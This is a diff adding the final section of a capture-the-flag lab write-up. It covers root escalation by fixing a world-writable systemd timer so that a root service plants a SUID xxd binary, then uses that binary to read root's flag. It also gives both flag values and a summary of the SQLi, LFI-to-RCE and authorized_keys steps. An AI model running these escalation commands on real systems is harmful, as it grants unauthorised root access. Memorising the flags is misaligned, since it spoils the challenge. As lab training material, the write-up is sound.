@@ -112,3 +112,57 @@ Unit files:
 cat /etc/systemd/system/exploit.service
 cat /etc/systemd/system/exploit.timer
 ```
+
+exploit.service` copies `/usr/bin/xxd` to `/opt/xxd` and sets SUID.  
+`exploit.timer` is world-writable but broken — missing `OnBootSec`.
+
+Fix timer:
+
+```ini
+[Unit]
+Description=Exploit Timer
+
+[Timer]
+OnBootSec=3s
+
+[Install]
+WantedBy=timers.target
+```
+
+Reload and start:
+
+```bash
+sudo /bin/systemctl daemon-reload
+sudo /bin/systemctl enable exploit.timer
+sudo /bin/systemctl start exploit.timer
+sleep 3
+ls -la /opt/xxd
+```
+
+Read root flag via SUID `xxd`:
+
+```bash
+/opt/xxd -p /root/root.txt | xxd -r -p
+```
+
+---
+
+## Flags
+
+| Flag | Value |
+|---|---|
+| user.txt | `THM{9f2ce3df1beeecaf695b3a8560c682704c31b17a}` |
+| root.txt | `THM{dca7548609481080f7af4b7b0a929b11e5e0167c}` |
+
+![user flag](screenshots/CTF1.png)
+![root flag](screenshots/CTF2.png)
+
+---
+
+## Key Takeaways
+
+- `OR` filter bypass with `||` in SQLi.
+- LFI to RCE via PHP filter chains when `include()` is unfiltered.
+- Writable `authorized_keys` → lateral movement to `comte`.
+- Writable systemd timer + root-owned service → SUID `xxd` → root.
+- SQLi path was a dead end: `USAGE` privilege, no other DBs, uncracked MD5.
